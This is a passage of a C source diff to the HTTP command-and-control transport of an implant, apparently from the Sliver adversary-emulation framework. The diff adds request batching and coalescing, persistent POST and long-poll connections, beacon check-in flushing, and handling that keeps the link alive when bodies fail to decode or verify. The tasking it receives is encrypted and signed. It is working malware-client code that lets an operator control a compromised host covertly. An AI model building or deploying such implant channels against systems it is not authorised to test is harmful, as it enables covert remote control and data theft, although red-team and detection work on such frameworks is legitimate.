+  if (sliver_encoder_encode(s->enc, wrapped, wrapped_len, &encoded, &encoded_len) != 0) {
     goto done;
   }
 
-  (void)snprintf(path, sizeof(path), "%s", s->base_path);
-  if (sliver_http_session_exchange(s, "POST", path, encoded, encoded_len, &status, &resp,
-                                  &resp_len) != 0) {
+  if (sliver_http_session_exchange(s, "POST", s->base_path, encoded, encoded_len, &status,
+                                   &resp, &resp_len) != 0) {
     goto done;
   }
   if (status != 200) {
@@ -405,7 +902,10 @@ int sliver_http_session_send(sliver_http_session_t *s, const void *envelope, siz
   size_t cipher_len = 0;
   unsigned char *encoded = NULL;
   size_t encoded_len = 0;
-  int status = 0;
+  unsigned char *request = NULL;
+  size_t request_len = 0;
+  long long now;
+  int rc = 0;
 
   if (s == NULL || !s->established) {
     return -1;
@@ -413,32 +913,64 @@ int sliver_http_session_send(sliver_http_session_t *s, const void *envelope, siz
   if (sliver_cipher_encrypt(s->key, envelope, len, &cipher, &cipher_len) != 0) {
     return -1;
   }
-  if (sliver_encoder_encode(s->enc, cipher, cipher_len, &encoded,
-                            &encoded_len) != 0) {
+  if (sliver_encoder_encode(s->enc, cipher, cipher_len, &encoded, &encoded_len) != 0) {
     free(cipher);
     return -1;
   }
   free(cipher);
-  {
-    int rc = sliver_http_session_exchange(s, "POST", s->base_path, encoded, encoded_len,
-                                         &status, NULL, NULL);
+  if (request_build(s, "POST", encoded, encoded_len, 1, &request, &request_len) != 0) {
     free(encoded);
-    if (rc != 0) {
-      return -1;
-    }
-  }
-  /* The listener answers 202 Accepted, 204 when it has nothing to say. */
-  if (status != 202 && status != 204) {
-    LOG_WARN("http-c2: send rejected (status %d)", status);
     return -1;
   }
-  return 0;
+  free(encoded);
+
+  /* Coalesce: a session profile batches frames that arrive together, a beacon
+   * must not (its check-in has to hit the wire before the interval sleep). The
+   * queue is capped so a stuck flush can never grow without bound. */
+  if (s->pending_len + request_len > HTTP_SESSION_MAX_PENDING) {
+    (void)session_flush(s);
+  }
+  if (s->pending_len + request_len <= HTTP_SESSION_MAX_PENDING) {
+    unsigned char *grown;
+    if (s->pending_len + request_len > s->pending_cap) {
+      size_t want = s->pending_cap == 0 ? 16384 : s->pending_cap;
+      while (want < s->pending_len + request_len) {
+        want *= 2;
+      }
+      grown = (unsigned char *)realloc(s->pending, want);
+      if (grown == NULL) {
+        free(request);
+        return -1;
+      }
+      s->pending = grown;
+      s->pending_cap = want;
+    }
+    memcpy(s->pending + s->pending_len, request, request_len);
+    s->pending_len += request_len;
+    if (s->pending_count == 0) {
+      s->pending_since_ms = sliver_now_ms();
+    }
+    s->pending_count++;
+  } else {
+    free(request);
+    LOG_WARN("http-c2: send queue full, dropping a frame");
+    return -1;
+  }
+  free(request);
+
+  now = sliver_now_ms();
+  if (sliver_config_is_beacon() || s->pending_count >= HTTP_SESSION_FLUSH_MAX_FRAMES ||
+      now - s->pending_since_ms >= HTTP_SESSION_FLUSH_WINDOW_MS) {
+    rc = session_flush(s);
+  }
+  return rc;
 }
 
 int sliver_http_session_recv(sliver_http_session_t *s, sliver_buf_t *env_out) {
   unsigned char *resp = NULL;
   size_t resp_len = 0;
   int status = 0;
+  int keep_alive = 1;
   int rc;
 
   if (env_out == NULL) {
@@ -448,17 +980,40 @@ int sliver_http_session_recv(sliver_http_session_t *s, sliver_buf_t *env_out) {
   if (s == NULL || !s->established) {
     return -1;
   }
-  rc = sliver_http_session_exchange(s, "GET", s->base_path, NULL, 0, &status, &resp,
-                                   &resp_len);
-  if (rc != 0) {
+  /* Anything queued went out before the poll: the poll may carry the answers. */
+  if (session_flush(s) != 0) {
+    return -1; /* the POST channel is gone: the caller must rebuild the session */
+  }
+  if (conn_open(s, 1, &s->poll_conn) != 0) {
     return -1;
   }
-  LOG_DEBUG("http-c2: poll status %d (%u bytes)", status, (unsigned)resp_len);
-  if (status == 0) {
-    free(resp);
-    return 1; /* long-poll timed out with nothing queued: idle */
+  {
+    unsigned char *request = NULL;
+    size_t request_len = 0;
+    if (request_build(s, "GET", NULL, 0, 1, &request, &request_len) != 0) {
+      return -1;
+    }
+    rc = conn_write_all((session_conn_t *)s->poll_conn, request, request_len);
+    free(request);
+    if (rc != 0) {
+      conn_release(&s->poll_conn);
+      return -1;
+    }
   }
-  if (status == 204) {
+  rc = conn_read_response(s, (session_conn_t *)s->poll_conn, &status, &resp, &resp_len,
+                          &keep_alive);
+  if (rc != 0) {
+    /* No response at all: the poll timed out (or the peer hung up). Either way the
+     * connection cannot be trusted for the next poll, so drop it. */
+    conn_release(&s->poll_conn);
+    LOG_DEBUG("http-c2: poll idle (no response)");
+    return 1;
+  }
+  if (!keep_alive) {
+    conn_release(&s->poll_conn);
+  }
+  LOG_DEBUG("http-c2: poll status %d (%u bytes)", status, (unsigned)resp_len);
+  if (status == 204 || status == 0) {
     free(resp);
     return 1; /* idle: nothing to do, keep the loop alive */
   }
@@ -467,11 +1022,13 @@ int sliver_http_session_recv(sliver_http_session_t *s, sliver_buf_t *env_out) {
     LOG_WARN("http-c2: session expired (403)");
     s->established = 0;
     s->have_cookie = 0;
+    conn_release(&s->post_conn);
+    conn_release(&s->poll_conn);
     return -1;
   }
   if (status != 200 || resp_len == 0) {
     free(resp);
-    return -1;
+    return 1; /* an empty 200 is not an envelope; the link is fine */
   }
   {
     unsigned char *decoded = NULL;
@@ -479,11 +1036,10 @@ int sliver_http_session_recv(sliver_http_session_t *s, sliver_buf_t *env_out) {
     const char *pubkey;
     size_t min_signed = SLIVER_MINISIGN_RAW_SIG_LEN + SLIVER_CHACHAPOLY_NONCE_LEN +
                         SLIVER_CHACHAPOLY_TAG_LEN;
-    if (sliver_encoder_decode(s->enc, resp, resp_len, &decoded, &decoded_len) !=
-        0) {
+    if (sliver_encoder_decode(s->enc, resp, resp_len, &decoded, &decoded_len) != 0) {
       LOG_WARN("http-c2: poll body failed to decode");
       free(resp);
-      return -1;
+      return 1; /* unusable body: drop it, the link is still alive */
     }
     free(resp);
     /* Downstream bodies are [74B minisign raw signature][nonce12||AEAD], because
@@ -500,19 +1056,19 @@ int sliver_http_session_recv(sliver_http_session_t *s, sliver_buf_t *env_out) {
       LOG_WARN("http-c2: poll body too short for a signed envelope (%u bytes)",
                (unsigned)decoded_len);
       free(decoded);
-      return -1;
+      return 1; /* dropped, link alive */
     }
     pubkey = sliver_config_secret(SLIVER_SECRET_MINISIGN_SERVER_PUBLIC_KEY);
     if (pubkey == NULL || pubkey[0] == '\0') {
       LOG_WARN("http-c2: no server minisign public key injected, refusing the body");
       free(decoded);
-      return -1;
+      return 1;
     }
     if (sliver_minisign_raw_verify(pubkey, decoded, decoded + SLIVER_MINISIGN_RAW_SIG_LEN,
                                    decoded_len - SLIVER_MINISIGN_RAW_SIG_LEN) != 0) {
       LOG_WARN("http-c2: poll body signature invalid (%u bytes)", (unsigned)decoded_len);
       free(decoded);
-      return -1;
+      return 1; /* dropped, link alive */
     }
     rc = sliver_cipher_decrypt(s->key, decoded + SLIVER_MINISIGN_RAW_SIG_LEN,
                                decoded_len - SLIVER_MINISIGN_RAW_SIG_LEN, &env_out->data,
@@ -521,7 +1077,7 @@ int sliver_http_session_recv(sliver_http_session_t *s, sliver_buf_t *env_out) {
       LOG_WARN("http-c2: poll body failed to decrypt (%u bytes)", (unsigned)decoded_len);
     }
     free(decoded);
-    return rc == 0 ? 0 : -1;
+    return rc == 0 ? 0 : 1;
   }
 }
 
@@ -529,6 +1085,13 @@ void sliver_http_session_close(sliver_http_session_t *s) {
   if (s == NULL) {
     return;
   }
+  /* Best effort: whatever is still queued goes out before the link is torn down. */
+  (void)session_flush(s);
+  conn_release(&s->post_conn);
+  conn_release(&s->poll_conn);
+  free(s->pending);
+  s->pending = NULL;
+  s->pending_cap = 0;
   s->established = 0;
   s->have_cookie = 0;
   s->cookie_name[0] = '\0';
